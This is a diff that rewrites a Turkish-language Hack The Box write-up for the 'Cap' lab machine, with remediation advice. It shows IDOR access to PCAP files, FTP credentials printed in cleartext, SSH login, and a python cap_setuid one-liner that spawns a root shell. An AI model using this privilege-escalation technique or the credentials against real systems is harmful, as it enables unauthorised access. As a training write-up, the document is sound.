@@ -1,16 +1,24 @@
 
+---
+layout: default
+title: "HTB - Cap"
+---
+
+# Hack The Box - Cap
+
+| Özellik | Detay |
+| :--- | :--- |
+| **Platform** | Hack The Box |
+| **İşletim Sistemi** | Linux |
+| **Zorluk** | Easy |
+| **Hedef IP** | 10.129.213.109 |
+| **Odak Noktası** | IDOR, PCAP Analizi, Linux Capabilities |
 
 ---
 
-\<div class="writeup-header">   \<span class="section-index">HACK THE BOX / RETIRED MACHINE\</span>   \<h1>Cap\<span style="color: var(--accent)">.\</span>\</h1>   \<p>IDOR · Cleartext Credentials · Linux Capabilities\</p> \</div>
+## 1. Keşif ve Port Taraması
 
-\<div class="machine-info">   \<div class="info-item">     \<span>PLATFORM\</span>     \<strong>Hack The Box\</strong>   \</div>   \<div class="info-item">     \<span>OS\</span>     \<strong>Linux\</strong>   \</div>   \<div class="info-item">     \<span>DIFFICULTY\</span>     \<strong class="accent-text">EASY\</strong>   \</div>   \<div class="info-item">     \<span>TARGET IP\</span>     \<strong>10.129.213.109\</strong>   \</div> \</div>
-
-\<div class="writeup-content" markdown="1">
-
-## 01 / Reconnaissance
-
-İlk olarak hedef sistemdeki açık portları ve servisleri belirlemek için Nmap taraması gerçekleştirildi:
+İlk olarak hedef sistemdeki açık portları ve çalışan servisleri belirlemek için Nmap taraması gerçekleştirildi.
 
 ```bash
 nmap -sC -sV -p- --min-rate 5000 -oN nmap.txt 10.129.213.109
@@ -19,43 +27,39 @@ nmap -sC -sV -p- --min-rate 5000 -oN nmap.txt 10.129.213.109
 Tarama sonucunda üç açık port tespit edildi:
 
 | Port | Servis |
-| ---- | ------ |
-| 21   | FTP    |
-| 22   | SSH    |
-| 80   | HTTP   |
+| :--- | :--- |
+| 21 | FTP |
+| 22 | SSH |
+| 80 | HTTP |
 
-Açık portlar incelendiğinde FTP, SSH ve HTTP servislerinin çalıştığı görüldü. İlk olarak web uygulaması üzerinde keşif yapılmasına karar verildi.
+HTTP servisinin çalıştığı görülerek ilk olarak web uygulaması üzerinde keşif yapılmasına karar verildi.
 
-## 02 / IDOR & PCAP Analysis
+## 2. Web Uygulaması İncelemesi ve IDOR
 
-Web uygulaması incelendiğinde `/data/0` adresinin ağ trafiği kayıtlarına erişim sağladığı görüldü.
+Web uygulaması incelenirken `/data/0` adresi keşfedildi. Bu endpoint üzerinden ağ trafiği kayıtlarına (PCAP) erişilebildiği görüldü.
 
-URL içerisindeki kayıt numarası değiştirilerek farklı PCAP dosyalarına erişilebildi. Bu durum IDOR (Insecure Direct Object Reference) zafiyetini ortaya çıkardı.
+URL içerisindeki kayıt numarası değiştirilerek farklı PCAP dosyalarına erişim sağlandı. Sunucu tarafında yeterli yetkilendirme kontrolü bulunmaması nedeniyle IDOR (Insecure Direct Object Reference) zafiyeti tespit edildi.
 
-IDOR, uygulamanın kullanıcı tarafından talep edilen nesneye erişim yetkisini sunucu tarafında yeterince kontrol etmemesi sonucunda oluşur. Bu durumda kullanıcı, normalde erişmemesi gereken başka kayıtlara ulaşabilir.
-
-İndirilen PCAP dosyası Wireshark ile analiz edildi. FTP trafiği incelendiğinde bağlantı sırasında kullanılan kimlik bilgileri tespit edildi:
+İndirilen PCAP dosyası Wireshark ile analiz edildi. FTP trafiği incelendiğinde kullanıcı adı ve parolanın açık metin olarak aktarıldığı görüldü.
 
 ```text
 Username: nathan
 Password: Buck3tH4TF0RM3!
 ```
 
-FTP protokolünün şifreleme sağlamaması nedeniyle kullanıcı adı ve parola ağ trafiğinde açık şekilde görülebiliyordu.
+FTP protokolünün varsayılan olarak şifreleme sağlamaması, kimlik bilgilerinin ağ trafiğinden elde edilmesine neden oldu.
 
-Elde edilen bilgiler, sonraki aşamada sisteme erişmek için kullanılacaktı.
+## 3. İlk Erişim (Initial Access)
 
-## 03 / Initial Access
-
-PCAP analizinden elde edilen kimlik bilgileriyle SSH bağlantısı kuruldu:
+PCAP analizinden elde edilen kimlik bilgileri kullanılarak hedef sisteme SSH bağlantısı gerçekleştirildi.
 
 ```bash
 ssh nathan@10.129.213.109
 ```
 
-Başarılı bağlantının ardından `nathan` kullanıcısı olarak sisteme erişim sağlandı.
+Bağlantının başarılı olmasıyla sisteme `nathan` kullanıcısı üzerinden erişim sağlandı.
 
-Mevcut kullanıcı ve sistem bilgilerini kontrol etmek için aşağıdaki komutlar kullanılabilir:
+Mevcut kullanıcı ve sistem bilgilerini kontrol etmek için aşağıdaki komutlar kullanıldı:
 
 ```bash
 whoami
@@ -63,7 +67,9 @@ id
 hostname
 ```
 
-Kullanıcı flag'i aşağıdaki komutla okundu:
+## 4. Kullanıcı Yetkisi (User Flag)
+
+İlk erişimin ardından kullanıcı dizininde bulunan flag dosyası okundu:
 
 ```bash
 cat user.txt
@@ -71,17 +77,15 @@ cat user.txt
 
 Böylece ilk erişim aşaması tamamlandı.
 
-## 04 / Privilege Escalation
+## 5. Yetki Yükseltme (Privilege Escalation)
 
-İlk erişim sonrasında hedef sistemde root yetkisine ulaşmak için ayrıcalık yükseltme yöntemleri araştırıldı.
-
-Linux sistemlerde dosyalara atanmış özel yetenekleri (Capabilities) kontrol etmek için `getcap` komutu kullanıldı:
+Root yetkisine ulaşmak için sistemdeki Linux Capabilities değerleri kontrol edildi.
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-Komutun çıktısında dikkat çeken satır:
+Komut çıktısında dikkat çeken dosya ve yetenekler şunlardı:
 
 ```text
 /usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
@@ -89,60 +93,81 @@ Komutun çıktısında dikkat çeken satır:
 
 Burada özellikle `cap_setuid` yeteneği önemliydi.
 
-Linux Capabilities, geleneksel root yetkilerini daha küçük ve belirli ayrıcalıklara böler. `cap_setuid` yeteneği ise bir işlemin kullanıcı kimliğini değiştirmesine izin verir.
+Linux Capabilities, geleneksel root yetkilerini daha küçük ve belirli ayrıcalıklara böler. `cap_setuid` yeteneği, bir işlemin kullanıcı kimliğini değiştirmesine izin verir.
 
-Python yorumlayıcısına bu yeteneğin verilmiş olması, mevcut kullanıcının root yetkisine geçebilmesine imkân tanıyordu.
+Python yorumlayıcısına bu yeteneğin atanmış olması, root yetkisine geçiş için kullanılabilecek bir yanlış yapılandırmaydı.
 
-Python kullanılarak işlem kimliği root olarak değiştirildi ve yeni bir shell başlatıldı:
+Aşağıdaki komutla işlem kimliği root olarak değiştirildi ve yeni bir shell başlatıldı:
 
 ```bash
 /usr/bin/python3.8 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
-Root erişimi aşağıdaki komutla doğrulandı:
+Elde edilen yetki aşağıdaki komutla doğrulandı:
 
 ```bash
 id
 ```
 
-Son olarak root flag okundu:
+## 6. Root Yetkisi (Root Flag)
+
+Root erişimi elde edildikten sonra son flag dosyası okundu:
 
 ```bash
 cat /root/root.txt
 ```
 
-Böylece makinede yetki yükseltme aşaması da tamamlandı.
+Böylece makinenin çözümü tamamlandı.
 
-## 05 / Attack Chain
+## 7. Saldırı Zinciri (Attack Chain)
 
-| Aşama                  | Bulgu / Teknik                                      |
-| :--------------------- | :-------------------------------------------------- |
-| Reconnaissance         | Nmap port ve servis taraması                        |
-| Enumeration            | HTTP uygulamasının incelenmesi                      |
-| Vulnerability          | IDOR                                                |
-| Information Disclosure | PCAP üzerinden FTP bilgilerinin elde edilmesi       |
-| Initial Access         | SSH ile `nathan` kullanıcısına erişim               |
-| Privilege Escalation   | Linux Capabilities yanlış yapılandırması            |
-| Root Access            | Python `cap_setuid` yeteneğinin kötüye kullanılması |
+| Aşama | Kullanılan Teknik |
+| :--- | :--- |
+| Keşif | Nmap port ve servis taraması |
+| Web İncelemesi | HTTP endpoint keşfi |
+| Zafiyet Tespiti | IDOR |
+| Bilgi Sızdırma | PCAP üzerinden FTP kimlik bilgilerinin elde edilmesi |
+| İlk Erişim | SSH ile `nathan` kullanıcısına erişim |
+| Yetki Yükseltme | Linux Capabilities yanlış yapılandırması |
+| Root Erişimi | Python `cap_setuid` yeteneğinin kötüye kullanılması |
 
-## 06 / Remediation
+## 8. Güvenlik Önerileri ve Çözüm Yolları (Remediation)
 
-**IDOR:** Kullanıcıların yalnızca yetkili oldukları kayıtlara erişebilmesi için sunucu tarafında nesne bazlı erişim kontrolü uygulanmalıdır. Kullanıcıdan gelen kayıt numaralarına doğrudan güvenilmemelidir.
+### IDOR Zafiyetine Karşı Önlemler
 
-**Credential Security:** FTP gibi şifrelenmemiş protokoller yerine SFTP veya SSH tercih edilmelidir. Kimlik bilgileri ağ trafiğinde açık metin olarak gönderilmemelidir.
+- Her istekte kullanıcının ilgili kaynağa erişim yetkisi sunucu tarafında doğrulanmalıdır.
+- Kullanıcıların yalnızca kendi yetkileri dahilindeki verilere erişmesi sağlanmalıdır.
+- Nesne kimliklerini tahmin etmeyi zorlaştırmak tek başına yeterli değildir; erişim kontrolü uygulanmalıdır.
+- Yetkisiz erişim denemeleri loglanmalı ve izlenmelidir.
 
-**Linux Capabilities:** Dosyalara gereksiz yetenekler atanmamalıdır. Özellikle `cap_setuid` gibi ayrıcalıklı yeteneklere sahip dosyalar düzenli olarak denetlenmelidir.
+### Kimlik Bilgilerinin Korunması
 
-## 07 / Key Takeaways
+- FTP gibi şifrelenmemiş protokoller yerine SFTP veya SSH kullanılmalıdır.
+- Kimlik bilgileri aktarım sırasında güvenli protokollerle korunmalıdır.
+- PCAP dosyalarına erişim sınırlandırılmalı ve hassas veriler güvenli şekilde saklanmalıdır.
+- Açığa çıkan parolalar değiştirilmeli ve başka sistemlerde tekrar kullanılıp kullanılmadığı kontrol edilmelidir.
+
+### Linux Capabilities Güvenliği
+
+- Sistemdeki dosyalara atanmış yetenekler düzenli olarak denetlenmelidir.
+- Gereksiz `cap_setuid` gibi ayrıcalıklar kaldırılmalıdır.
+- Uygulamalara yalnızca ihtiyaç duydukları minimum yetkiler verilmelidir.
+- Ayrıcalıklı dosyalar ve beklenmeyen yetki değişiklikleri düzenli olarak kontrol edilmelidir.
+
+### İzleme ve Loglama
+
+- Yetkisiz nesne erişimi girişimleri izlenmelidir.
+- Güvensiz protokol kullanımları tespit edilmelidir.
+- Beklenmeyen kullanıcı kimliği değişiklikleri ve ayrıcalık yükseltme davranışları loglanmalıdır.
+
+## 9. Öğrenilenler (Key Takeaways)
 
 Bu makinede üç önemli konuda pratik kazanıldı:
 
-- **IDOR:** URL içerisindeki nesne tanımlayıcısının değiştirilmesiyle yetkisiz verilere erişilebildiğini gözlemledim.
-- **PCAP Analysis:** Wireshark kullanarak ağ trafiğini analiz ettim ve FTP üzerinden gönderilen kimlik bilgilerini tespit ettim.
-- **Linux Capabilities:** `getcap` komutuyla ayrıcalıklı dosyaları belirledim ve `cap_setuid` yanlış yapılandırmasını kullanarak root erişimi elde ettim.
+- **IDOR:** URL içerisindeki nesne tanımlayıcısının değiştirilmesiyle yetkisiz verilere erişilebildiği gözlemlendi.
+- **PCAP Analizi:** Wireshark kullanılarak ağ trafiği incelendi ve FTP üzerinden gönderilen kimlik bilgileri tespit edildi.
+- **Linux Capabilities:** `getcap` komutuyla ayrıcalıklı dosyalar belirlendi ve `cap_setuid` yanlış yapılandırması kullanılarak root erişimi elde edildi.
 
 ---
 
-\<a href="{{ '/' | relative_url }}">← Ana Sayfaya Dön\</a>
-
-\</div>
+<a href="{{ '/' | relative_url }}">← Ana Sayfaya Dön</a>
